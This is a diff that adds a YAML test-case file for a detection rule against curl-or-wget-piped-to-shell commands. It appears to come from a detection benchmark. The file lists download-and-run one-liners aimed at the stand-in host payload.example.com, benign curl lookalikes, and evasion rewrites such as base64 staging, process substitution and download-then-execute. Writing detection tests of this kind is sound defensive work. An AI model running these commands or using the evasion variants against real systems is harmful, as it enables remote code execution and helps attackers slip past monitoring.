@@ -1,0 +1,40 @@
+name: linux-curl-pipe-sh
+description: >-
+  Download-and-run one-liners, ordinary downloads, and rewrites of the attack. The attacks use sh -c, because that is how
+  cron jobs, services and droppers start them.
+profile: local-mock
+rule_path: ../rules/linux_curl_pipe_sh.yml
+true_positives:
+  - name: curl piped to sh
+    command: sh -c 'curl -fsSL http://payload.example.com/install.sh | sh'
+    tags: [attack.t1059.004]
+  - name: curl piped to sudo bash
+    command: bash -c 'curl -s https://payload.example.com/run | sudo bash'
+    tags: [attack.t1059.004]
+false_positives:
+  - name: health check
+    command: sh -c 'curl -fsS https://status.example.com/health'
+  - name: download to a file
+    command: curl -fsSL https://downloads.example.com/tool.tar.gz -o /tmp/tool.tar.gz
+  - name: json piped to jq
+    command: sh -c 'curl -s https://api.example.com/v1/items | jq .'
+  - name: checksum of a download
+    command: sh -c 'curl -fsSL https://downloads.example.com/tool.tar.gz | sha256sum'
+  - name: search for a shell script name
+    command: sh -c 'curl -s https://downloads.example.com/index.txt | grep install.sh'
+  - name: local script piped to sh
+    command: sh -c 'printf "echo detbench-lab" | sh'
+evasion_mutations:
+  - name: wget in place of curl
+    command: sh -c 'wget -qO- http://payload.example.com/install.sh | sh'
+  - name: base64 decode stage
+    command: bash -c 'curl -s http://payload.example.com/p.b64 | base64 -d | bash'
+  - name: full path to the shell
+    command: sh -c 'curl -s http://payload.example.com/install.sh | /usr/bin/dash'
+  - name: process substitution
+    command: bash -c 'bash <(curl -s http://payload.example.com/install.sh)'
+  - name: command substitution
+    command: bash -c 'sh -c "$(curl -fsSL http://payload.example.com/install.sh)"'
+  - name: download first and run later
+    description: Stays uncaught on purpose. It needs a rule that links a file write to a later execution.
+    command: sh -c 'curl -s http://payload.example.com/install.sh -o /tmp/.x; sh /tmp/.x'
